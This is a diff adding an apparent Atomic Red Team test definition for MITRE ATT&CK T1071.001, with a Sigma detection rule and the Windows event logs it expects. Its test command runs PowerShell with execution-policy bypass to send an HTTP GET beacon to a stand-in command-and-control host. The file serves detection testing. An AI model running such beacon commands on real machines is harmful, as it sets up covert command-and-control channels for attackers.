@@ -1,0 +1,26 @@
+id: T1071.001
+name: Application Layer Protocol (HTTP GET)
+tactic: command_and_control
+platform: windows
+risk_level: Low
+description: 'Atomic Red Team test: Application Layer Protocol (HTTP GET). MITRE ATT&CK T1071.001 - Command and Control.'
+mitre_attack:
+  tactic: Command and Control
+  tactic_id: TA0011
+  technique: Application Layer Protocol (HTTP GET)
+  subtechnique: '001'
+atomic_tests:
+- name: Application Layer Protocol (HTTP GET)
+  command: powershell -ep bypass -c "Invoke-RestMethod -Uri 'https://c2.attacker.test/beacon' -Method GET"
+  cleanup: null
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Application Layer Protocol (HTTP GET)\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains:\
+    \ 'Invoke-RestMethod'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Application Layer Protocol (HTTP GET)
+demo_output: HTTP GET beacon sent to c2.attacker.test - C2 channel test
